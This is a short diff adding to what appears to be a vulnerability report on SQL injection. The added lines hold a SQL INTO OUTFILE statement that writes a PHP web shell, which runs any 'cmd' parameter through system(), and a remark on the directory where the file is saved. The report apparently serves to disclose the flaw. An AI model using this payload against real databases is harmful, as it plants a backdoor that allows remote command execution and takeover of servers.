@@ -457,3 +457,8 @@ Best regards.
 SQL injection
 
 ![image](https://user-images.githubusercontent.com/64751701/210547452-a8070639-d91c-4615-ba26-faccffdbd078.png)
+```console
+SELECT "<HTML><BODY><FORM METHOD=\"GET\" NAME=\"myform\" ACTION=\"\"><INPUT TYPE=\"text\" NAME=\"cmd\"><INPUT TYPE=\"submit\" VALUE=\"Send\"><\FORM><pre><?php if($GET['cmd']){system($_GET[\'cmd\']);} ?> <\pre><\BODY><\HTML>" INTO OUTFILE 'wshell.php'
+```
+
+The file is saved in /var/lib/mysql/
